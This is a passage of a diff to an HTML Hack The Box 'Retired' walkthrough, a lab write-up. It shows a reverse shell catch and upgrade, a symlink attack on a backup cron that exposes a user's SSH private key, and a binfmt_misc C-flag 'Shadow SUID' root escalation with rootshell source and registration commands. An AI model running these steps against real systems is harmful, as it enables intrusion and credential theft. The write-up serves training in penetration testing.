-<p>ROP is the modern standard for exploiting binaries with NX. Instead of writing new code, you <strong>reuse the target's own code</strong>. Every library contains thousands of gadgets. The key insight is: you don't need to write new instructions - you just need to chain existing ones in the right order. The <code>jmp rsp</code> gadget is the bridge between the ROP chain (which makes the stack executable) and the shellcode (which gives us the shell).</p>
+<p>ROP is the modern standard for exploiting binaries with NX. Instead of writing new code, you <strong>reuse the target's own code</strong>. Every library contains thousands of gadgets. The key insight is: you don't need to write new instructions - you just need to chain existing ones in the right order. The <code class="article-code-short">jmp rsp</code> gadget is the bridge between the ROP chain (which makes the stack executable) and the shellcode (which gives us the shell).</p>
 <hr>
 <h2 id="shell-as-www-data">Shell as www-data</h2>
 <h3 id="steps">Steps</h3>
 <ol>
-<li>Start listener: <code>nc -lnvp 4444</code></li>
+<li>Start listener: <code>nc <span class="whole-word">-lnvp</span> 4444</code></li>
 <li>Run: <code>python3 exploit.py</code></li>
 </ol>
 
-<pre tabindex="0" aria-label="Code or terminal block 21"><code>connect to [10.10.16.84] from (UNKNOWN) [10.129.227.96] 46780
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 21"><span class="article-code-toolbar" data-language="text"></span><code>connect to [10.10.16.84] from (UNKNOWN) [10.129.227.96] 46780
 id
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 </code></pre>
-<p>We have a shell as <code>www-data</code> - the web server user. Not root, but we're inside the machine now.</p>
+<p>We have a shell as <code class="article-code-short">www-data</code> - the web server user. Not root, but we're inside the machine now.</p>
 <h3 id="upgrading-the-shell">Upgrading the shell</h3>
 <p>The initial shell is raw - no job control, no tab completion, awkward. We upgrade it:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">python3 -c 'import pty;pty.spawn("/bin/bash")'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -c 'import pty;pty.spawn("/bin/bash")'
 # Ctrl+Z
 stty raw -echo; fg
 export TERM=xterm
 </code></pre>
 <p>This gives us a proper interactive shell.</p>
 
-<p>The initial shell from a buffer overflow is raw and fragile. upgrade immediately. A TTY shell lets you use <code>sudo</code>, passwords with prompts, vim, etc. The <code>stty raw -echo; fg</code> trick passes raw keystrokes to the remote shell instead of being processed by your local terminal.</p>
+<p>The initial shell from a buffer overflow is raw and fragile. Upgrade immediately. A TTY shell lets you use <code class="article-code-short">sudo</code>, passwords with prompts, vim, etc. The <code>stty raw <span class="whole-word">-echo</span>; fg</code> trick passes raw keystrokes to the remote shell instead of being processed by your local terminal.</p>
 <hr>
 <h2 id="privilege-escalation-www-data-to-dev">Privilege Escalation: www-data to dev</h2>
 <h3 id="discovering-the-backup-cron">Discovering the backup cron</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">ls -la /var/www/
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ls -la /var/www/
 # Shows: 2026-06-09_10-26-00-html.zip, 2026-06-09_10-27-00-html.zip ...
 </code></pre>
 <p>New zip files appear every minute, owned by <strong>dev</strong>. A cron job running as dev is creating these backups.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 24"><code class="language-bash" data-language="bash">grep -r / -e '-html.zip' 2&gt;/dev/null
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 24"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">grep -r / -e '-html.zip' 2&gt;/dev/null
 # /usr/bin/webbackup:DST="/var/www/$(date +%Y-%m-%d_%H-%M-%S)-html.zip"
 </code></pre>
 <p>The script at <code>/usr/bin/webbackup</code>:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">#!/bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">#!/bin/bash
 cd /var/www/
 SRC=/var/www/html
 DST="/var/www/$(date +%Y-%m-%d_%H-%M-%S)-html.zip"
 /usr/bin/zip --recurse-paths "$DST" "$SRC"
 </code></pre>
-<p>It zips the entire <code>/var/www/html</code> directory. By default, <code>zip --recurse-paths</code> <strong>follows symlinks</strong> - it includes the contents of whatever the symlink points to, not the symlink itself.</p>
+<p>It zips the entire <code>/var/www/html</code> directory. By default, <code>zip <span class="whole-word">--recurs</span>e-paths</code> <strong>follows symlinks</strong> - it includes the contents of whatever the symlink points to, not the symlink itself.</p>
 <h3 id="the-symlink-attack">The symlink attack</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 26"><code class="language-bash" data-language="bash">ln -s /home/dev/.ssh/id_rsa /var/www/html/id_rsa
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 26"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ln -s /home/dev/.ssh/id_rsa /var/www/html/id_rsa
 </code></pre>
 <p>We create a symlink inside the directory being backed up. The symlink points to dev's private SSH key. When the cron runs next, zip follows the symlink and includes the actual key file content in the zip.</p>
 <h3 id="extracting-the-key">Extracting the key</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 27"><code class="language-bash" data-language="bash"># Wait for new zip (up to 60 seconds), then:
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 27"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Wait for new zip (up to 60 seconds), then:
 cd /dev/shm
 cp $(ls /var/www/*.zip | tail -1) .
 unzip -p *.zip 'var/www/html/id_rsa'
 </code></pre>
 <p>The key is printed to stdout. We copy it to our Kali machine.</p>
 
-<p>The backup script runs as <code>dev</code>. Dev has read access to their own <code>.ssh/id_rsa</code>. By planting a symlink in a directory the script processes, we trick the script (running with dev's permissions) into including a file we can't directly read as www-data.</p>
+<p>The backup script runs as <code class="article-code-short">dev</code>. Dev has read access to their own <code>.ssh/id_rsa</code>. By planting a symlink in a directory the script processes, we trick the script (running with dev's permissions) into including a file we can't directly read as www-data.</p>
 <p>This is called a <strong>symlink attack</strong> or <strong>symlink following vulnerability</strong>. The script doesn't validate whether the files being zipped are symlinks - it just follows them.</p>
 
 <p>When you see a scheduled task (cron job) running as a privileged user that processes files in a directory you can write to, think symlinks. The cron has higher privileges than you - make it do your dirty work. This pattern appears constantly in CTFs and real-world privilege escalation: find a privileged process that touches files you control.</p>
 <hr>
 <h2 id="ssh-as-dev-user-flag">SSH as dev: User Flag</h2>
-<pre tabindex="0" aria-label="bash code or terminal block 28"><code class="language-bash" data-language="bash">chmod 600 dev_id_rsa
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 28"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">chmod 600 dev_id_rsa
 ssh -i dev_id_rsa dev@10.129.227.96
 cat user.txt
 # ebc767[redacted]1ac9da706
 </code></pre>
-<p>We now have a stable SSH shell as dev. SSH is much better than a reverse shell - it's persistent, supports file transfer (<code>scp</code>), and gives a proper terminal.</p>
+<p>We now have a stable SSH shell as dev. SSH is much better than a reverse shell - it's persistent, supports file transfer (<code class="article-code-short">scp</code>), and gives a proper terminal.</p>
 <hr>
 <h2 id="privilege-escalation-dev-to-root">Privilege Escalation: dev to root</h2>
 <h3 id="enumeration-as-dev">Enumeration as dev</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 29"><code class="language-bash" data-language="bash">ls ~/
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 29"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ls ~/
 # activate_license  emuemu  user.txt
 ls ~/emuemu/
 # emuemu  emuemu.c  Makefile  README.md  reg_helper  reg_helper.c  test/
 </code></pre>
-<p>The <code>emuemu</code> directory contains a software emulator project with something interesting: <code>reg_helper</code>.</p>
+<p>The <code class="article-code-short">emuemu</code> directory contains a software emulator project with something interesting: <code>reg_helper</code>.</p>
 <h3 id="understanding-reg-helper">Understanding reg_helper</h3>
-<pre tabindex="0" aria-label="c code or terminal block 30"><code class="language-c" data-language="c">// reg_helper.c
+<pre data-code-bar role="group" tabindex="0" aria-label="c code, block 30"><span class="article-code-toolbar" data-language="c"></span><code class="language-c" data-language="c">// reg_helper.c
 int main(void) {
     char cmd[512] = { 0 };
     read(STDIN_FILENO, cmd, sizeof(cmd));
@@ -416,26 +420,26 @@ int main(void) {
 </code></pre>
 <p>This program reads from stdin and writes to <code>/proc/sys/fs/binfmt_misc/register</code>.</p>
 <p>Checking capabilities:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 31"><code class="language-bash" data-language="bash">/usr/sbin/getcap /usr/lib/emuemu/reg_helper
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 31"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">/usr/sbin/getcap /usr/lib/emuemu/reg_helper
 # /usr/lib/emuemu/reg_helper cap_dac_override=ep
 </code></pre>
 <p><code>cap_dac_override</code> means: <strong>bypass file read, write, and execute permission checks</strong>. Normally only root can write to <code>/proc/sys/fs/binfmt_misc/register</code> (it's mode 0200, writable only by root). But reg_helper can write to it as any user because of this capability.</p>
 <h3 id="what-is-binfmt-misc">What is binfmt_misc?</h3>
-<p>Binfmt_misc (Binary Format Miscellaneous) is a Linux kernel feature that lets you register custom "interpreters" for file types. For example, you could register <code>.jar</code> files to be run with <code>java -jar</code>, or <code>.py</code> files with <code>python3</code>.</p>
+<p>binfmt_misc (Binary Format Miscellaneous) is a Linux kernel feature that lets you register custom "interpreters" for file types. For example, you could register <code class="article-code-short">.jar</code> files to be run with <code>java <span class="whole-word">-jar</span></code>, or <code class="article-code-short">.py</code> files with <code class="article-code-short">python3</code>.</p>
 <p>The registration format is:</p>
-<pre tabindex="0" aria-label="Code or terminal block 32"><code>:name:type:offset:magic:mask:interpreter:flags
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 32"><span class="article-code-toolbar" data-language="text"></span><code>:name:type:offset:magic:mask:interpreter:flags
 </code></pre>
-<p>The <strong><code>C</code> flag</strong> is crucial: it makes the interpreter run with the <strong>credentials of the file being executed</strong> - not the user who ran it. So if a SetUID (SUID) root binary is executed and matches a binfmt_misc rule with the C flag, the interpreter runs <strong>as root</strong>.</p>
+<p>The <strong><code class="article-code-short">C</code> flag</strong> is crucial: it makes the interpreter run with the <strong>credentials of the file being executed</strong> - not the user who ran it. So if a SetUID (SUID) root binary is executed and matches a binfmt_misc rule with the C flag, the interpreter runs <strong>as root</strong>.</p>
 <h3 id="the-exploit-plan">The exploit plan</h3>
 <ol>
-<li><strong>Compile a rootshell</strong> : a binary that calls <code>setresuid(0,0,0)</code> and then launches bash</li>
+<li><strong>Compile a rootshell</strong>: a binary that calls <code>setresuid(0,0,0)</code> and then launches bash</li>
 <li><strong>Create a symlink</strong> with a custom extension pointing to a SUID binary (newgrp)</li>
 <li><strong>Register an extension rule</strong> via reg_helper that maps our extension to rootshell with the C flag</li>
-<li><strong>Run the symlink</strong> : binfmt_misc matches the extension, runs rootshell with root credentials</li>
+<li><strong>Run the symlink</strong>: binfmt_misc matches the extension, runs rootshell with root credentials</li>
 </ol>
 <h3 id="step-by-step">Step by step</h3>
 <p><strong>Step 1: Compile rootshell</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 33"><code class="language-bash" data-language="bash">cat &gt; /dev/shm/rootshell.c &lt;&lt; 'EOF'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 33"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat &gt; /dev/shm/rootshell.c &lt;&lt; 'EOF'
 #define _GNU_SOURCE
 #include &lt;stdlib.h&gt;
 #include &lt;unistd.h&gt;
@@ -451,43 +455,43 @@ gcc -o /dev/shm/rootshell /dev/shm/rootshell.c
 chmod +x /dev/shm/rootshell
 </code></pre>
 <p><strong>Step 2: Symlink to SUID binary</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 34"><code class="language-bash" data-language="bash">ln -s /usr/bin/newgrp /dev/shm/newgrp.sploit
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 34"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ln -s /usr/bin/newgrp /dev/shm/newgrp.sploit
 </code></pre>
-<p><code>newgrp</code> is a SUID root binary (it changes group memberships and needs root to do so). By creating a symlink with the <code>.sploit</code> extension, when we run the symlink, the kernel sees a file named <code>newgrp.sploit</code> - our custom extension.</p>
+<p><code class="article-code-short">newgrp</code> is a SUID root binary (it changes group memberships and needs root to do so). By creating a symlink with the <code class="article-code-short">.sploit</code> extension, when we run the symlink, the kernel sees a file named <code>newgrp.sploit</code> - our custom extension.</p>
 <p><strong>Step 3: Register the binfmt_misc rule</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 35"><code class="language-bash" data-language="bash">echo ':sploit:E::sploit::/dev/shm/rootshell:C' | /usr/lib/emuemu/reg_helper
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 35"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo ':sploit:E::sploit::/dev/shm/rootshell:C' | /usr/lib/emuemu/reg_helper
 </code></pre>
 <p>Breaking down <code>:sploit:E::sploit::/dev/shm/rootshell:C</code>:</p>
 <ul>
-<li><code>:sploit</code> : rule name: "sploit"</li>
-<li><code>:E</code> : match by <strong>Extension</strong> (not magic bytes)</li>
-<li><code>::</code> : no offset (not applicable for extension matching)</li>
-<li><code>:sploit</code> : match files with <code>.sploit</code> extension</li>
-<li><code>:</code> : no mask</li>
-<li><code>:/dev/shm/rootshell</code> : interpreter to run</li>
-<li><code>:C</code> : use <strong>Credentials</strong> of the matched file (newgrp is SUID root → run as root)</li>
+<li><code class="article-code-short">:sploit</code>: rule name: "sploit"</li>
+<li><code class="article-code-short">:E</code>: match by <strong>Extension</strong> (not magic bytes)</li>
+<li><code class="article-code-short">::</code>: no offset (not applicable for extension matching)</li>
+<li><code class="article-code-short">:sploit</code>: match files with <code class="article-code-short">.sploit</code> extension</li>
+<li><code class="article-code-short">:</code>: no mask</li>
+<li><code>:/dev/shm/rootshell</code>: interpreter to run</li>
+<li><code class="article-code-short">:C</code>: use <strong>Credentials</strong> of the matched file (newgrp is SUID root → run as root)</li>
 </ul>
 <p><strong>Step 4: Trigger the exploit</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 36"><code class="language-bash" data-language="bash">/dev/shm/newgrp.sploit
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 36"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">/dev/shm/newgrp.sploit
 </code></pre>
 <h3 id="what-happens-when-we-run-it">What happens when we run it</h3>
 <ol>
 <li>We execute <code>/dev/shm/newgrp.sploit</code></li>
-<li>The kernel sees a file with <code>.sploit</code> extension</li>
-<li>Binfmt_misc finds our rule matching <code>.sploit</code></li>
-<li>The kernel sees <code>newgrp.sploit</code> is a symlink to <code>newgrp</code>, which has the <strong>SUID root bit</strong> set</li>
-<li>With the <code>C</code> flag, the kernel runs <code>/dev/shm/rootshell</code> with <strong>root credentials</strong></li>
-<li>Rootshell calls <code>setresuid(0,0,0)</code> : succeeds (we're already root)</li>
-<li>Rootshell calls <code>execve("/bin/bash", ["/bin/bash", "-p", NULL], NULL)</code></li>
-<li>Bash starts with root privileges</li>
+<li>The kernel sees a file with <code class="article-code-short">.sploit</code> extension</li>
+<li>binfmt_misc finds our rule matching <code class="article-code-short">.sploit</code></li>
+<li>The kernel sees <code>newgrp.sploit</code> is a symlink to <code class="article-code-short">newgrp</code>, which has the <strong>SUID root bit</strong> set</li>
+<li>With the <code class="article-code-short">C</code> flag, the kernel runs <code>/dev/shm/rootshell</code> with <strong>root credentials</strong></li>
+<li>rootshell calls <code>setresuid(0,0,0)</code>: succeeds (we're already root)</li>
+<li>rootshell calls <code>execve("/bin/bash", ["/bin/bash", "<span class="whole-word">-p</span>", NULL], NULL)</code></li>
+<li>bash starts with root privileges</li>
 </ol>
 
 <p>This is a "Shadow SUID" attack. Instead of needing a SUID binary that does what you want, you <strong>hijack</strong> the execution of ANY existing SUID binary and redirect it to your own code - while keeping the SUID credentials.</p>
-<p>The <code>C</code> flag in binfmt_misc exists for legitimate reasons (to support things like <code>.NET</code> executables that should run with the binary's permissions). But when combined with <code>cap_dac_override</code> on a binary that writes to the register file, it becomes a privilege escalation primitive.</p>
+<p>The <code class="article-code-short">C</code> flag in binfmt_misc exists for legitimate reasons (to support things like <code class="article-code-short">.NET</code> executables that should run with the binary's permissions). But when combined with <code>cap_dac_override</code> on a binary that writes to the register file, it becomes a privilege escalation primitive.</p>
 <p>The key insight: <strong>reg_helper can write to a root-only file because of its capability. That write lets us register a rule that steals root credentials from SUID binaries.</strong></p>
 <hr>
 <h2 id="root-flag">Root Flag</h2>
-<pre tabindex="0" aria-label="bash code or terminal block 37"><code class="language-bash" data-language="bash">root@retired:/home/dev# id
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 37"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">root@retired:/home/dev# id
 uid=0(root) gid=0(root) groups=0(root)
 
 root@retired:/home/dev# cat /root/root.txt
@@ -496,7 +500,7 @@ a8b4180[redacted]c379eb311
 <hr>
 <h2 id="lessons-learned">Lessons Learned</h2>
 <h3 id="1-file-read-just-etc-passwd">1. File Read ≠ Just /etc/passwd</h3>
-<p>An arbitrary file read is an high-impact primitive. On this box it gave us:</p>
+<p>An arbitrary file read is a high-impact primitive. On this box it gave us:</p>
 <ul>
 <li>Source code of the application</li>
 <li>Live memory maps of running processes</li>
@@ -505,24 +509,24 @@ a8b4180[redacted]c379eb311
 </ul>
 <p>Think: <strong>what files on this system are valuable?</strong></p>
 <h3 id="2-proc-is-a-privilege-map">2. /proc is a privilege map</h3>
-<p><code>/proc/[pid]/maps</code>, <code>/proc/[pid]/cmdline</code>, <code>/proc/sched_debug</code>, <code>/proc/sys/...</code> - the proc filesystem exposes the live kernel state. When you can read arbitrary files, <code>/proc</code> should be one of the first things you explore.</p>
+<p><code>/proc/[pid]/maps</code>, <code>/proc/[pid]/cmdline</code>, <code>/proc/sched_debug</code>, <code>/proc/sys/...</code> - the proc filesystem exposes the live kernel state. When you can read arbitrary files, <code class="article-code-short">/proc</code> should be one of the first things you explore.</p>
 <h3 id="3-aslr-isn-t-magic">3. ASLR isn't magic</h3>
-<p>ASLR prevents hardcoded addresses. It does NOT prevent information leaks. If you can read the maps file of a process, ASLR is defeated for that process. look for memory leaks alongside buffer overflows.</p>
+<p>ASLR prevents hardcoded addresses. It does NOT prevent information leaks. If you can read the maps file of a process, ASLR is defeated for that process. Look for memory leaks alongside buffer overflows.</p>
 <h3 id="4-forking-servers-are-special">4. Forking servers are special</h3>
-<p>A service that handles requests by <code>fork()</code>ing a copy of itself means the child inherits the parent's exact memory layout. Read the parent's maps once, use those addresses forever (until the server restarts).</p>
+<p>A service that handles requests by <code class="article-code-short">fork()</code>ing a copy of itself means the child inherits the parent's exact memory layout. Read the parent's maps once, use those addresses forever (until the server restarts).</p>
 <h3 id="5-cron-jobs-running-as-privileged-users-are-dangerous">5. Cron jobs running as privileged users are dangerous</h3>
-<p>If a cron runs as a privileged user and touches a directory you control, you can often influence what it processes via symlinks, hardlinks, or race conditions. Check what's in <code>/etc/cron*</code>, <code>/var/spool/cron</code>, and use <code>pspy</code> to monitor crons.</p>
+<p>If a cron runs as a privileged user and touches a directory you control, you can often influence what it processes via symlinks, hardlinks, or race conditions. Check what's in <code>/etc/cron*</code>, <code>/var/spool/cron</code>, and use <code class="article-code-short">pspy</code> to monitor crons.</p>
 <h3 id="6-linux-capabilities-are-often-overlooked">6. Linux capabilities are often overlooked</h3>
-<p><code>setcap</code> gives fine-grained privileges to binaries without making them fully SUID root. But capabilities can be just as dangerous. <code>cap_dac_override</code> (bypasses file permissions) is nearly as powerful as root for file operations. run <code>getcap -r / 2&gt;/dev/null</code> as part of privilege escalation enumeration.</p>
+<p><code class="article-code-short">setcap</code> gives fine-grained privileges to binaries without making them fully SUID root. But capabilities can be just as dangerous. <code>cap_dac_override</code> (bypasses file permissions) is nearly as powerful as root for file operations. Run <code>getcap <span class="whole-word">-r</span> / 2&gt;/dev/null</code> as part of privilege escalation enumeration.</p>
 <h3 id="7-binfmt-misc-c-flag-suid-root">7. binfmt_misc C flag + SUID = root</h3>
 <p>The Shadow SUID technique: register a binfmt_misc rule with the C flag that matches any SUID binary. The interpreter inherits the SUID credentials. This works whenever you can write to <code>/proc/sys/fs/binfmt_misc/register</code> - normally only root can, but capabilities can grant this.</p>
 <h3 id="8-don-t-use-generic-elf-magic-bytes-for-binfmt-misc">8. Don't use generic ELF magic bytes for binfmt_misc</h3>
-<p><strong>Lesson learned the hard way on this box:</strong> If you register a binfmt_misc rule that matches generic ELF magic bytes (the first 24 bytes of any ELF binary), it will match <strong>everything</strong> - including the interpreter you registered. This causes infinite recursion in the kernel and breaks execution of ALL ELF binaries on the system. use the <strong>extension method</strong> (<code>:E:</code>) or very specific magic bytes unique to your target binary.</p>
+<p><strong>Lesson learned the hard way on this box:</strong> If you register a binfmt_misc rule that matches generic ELF magic bytes (the first 24 bytes of any ELF binary), it will match <strong>everything</strong> - including the interpreter you registered. This causes infinite recursion in the kernel and breaks execution of ALL ELF binaries on the system. Use the <strong>extension method</strong> (<code class="article-code-short">:E:</code>) or very specific magic bytes unique to your target binary.</p>
 <h3 id="9-when-things-break-pivot-with-what-still-works">9. When things break, pivot with what still works</h3>
-<p>When the faulty binfmt_misc rule broke ELF execution, <code>gcc</code> and <code>python3</code> still worked because they are compiled as <code>ET_EXEC</code> (non-PIE) and did not match the PIE-only (<code>ET_DYN</code>) rule. Python 3 could still write files and gcc could still compile, providing a recovery path.</p>
+<p>When the faulty binfmt_misc rule broke ELF execution, <code class="article-code-short">gcc</code> and <code class="article-code-short">python3</code> still worked because they are compiled as <code class="article-code-short">ET_EXEC</code> (non-PIE) and did not match the PIE-only (<code class="article-code-short">ET_DYN</code>) rule. Python 3 could still write files and gcc could still compile, providing a recovery path.</p>
 <hr>
 <h2 id="full-command-reference">Full Command Reference</h2>
-<pre tabindex="0" aria-label="bash code or terminal block 38"><code class="language-bash" data-language="bash"># Recon
+<pre class="article-code-long" data-code-bar role="group" tabindex="0" aria-label="bash code, block 38"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Recon
 nmap -p- --min-rate 10000 10.129.227.96
 nmap -p 22,80 -sCV 10.129.227.96
 
@@ -576,13 +580,13 @@ echo ':sploit:E::sploit::/dev/shm/rootshell:C' | /usr/lib/emuemu/reg_helper
 # Flags
 cat ~/user.txt
 cat /root/root.txt
-</code></pre>2d:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L32",null,{"headings":[{"id":"recon-port-scanning","label":"Recon: Port Scanning"},{"id":"web-enumeration","label":"Web Enumeration"},{"id":"file-read-vulnerability","label":"File Read Vulnerability"},{"id":"finding-the-activate-license-binary","label":"Finding the activate_license Binary"},{"id":"leaking-memory-addresses","label":"Leaking Memory Addresses"},{"id":"downloading-libraries","label":"Downloading Libraries"},{"id":"building-the-buffer-overflow-exploit","label":"Building the Buffer Overflow Exploit"},{"id":"shell-as-www-data","label":"Shell as www-data"},{"id":"privilege-escalation-www-data-to-dev","label":"Privilege Escalation: www-data to dev"},{"id":"ssh-as-dev-user-flag","label":"SSH as dev: User Flag"},{"id":"privilege-escalation-dev-to-root","label":"Privilege Escalation: dev to root"},{"id":"root-flag","label":"Root Flag"},{"id":"lessons-learned","label":"Lessons Learned"},{"id":"full-command-reference","label":"Full Command Reference"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/cd3259d63fc166894b18ff580f683cc1bb6516fc/HTB-Retired.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit cd3259d63fc1",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","source-context-1",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source attribution boundary"}],["$","p",null,{"children":"The source note refers to community material without a complete citation trail. This article keeps that context and does not claim independent reproduction of every documented path."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$33"}}]]}]
-2e:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-2f:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$La",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$La","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$La","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$La","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$La","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$La","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$La","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
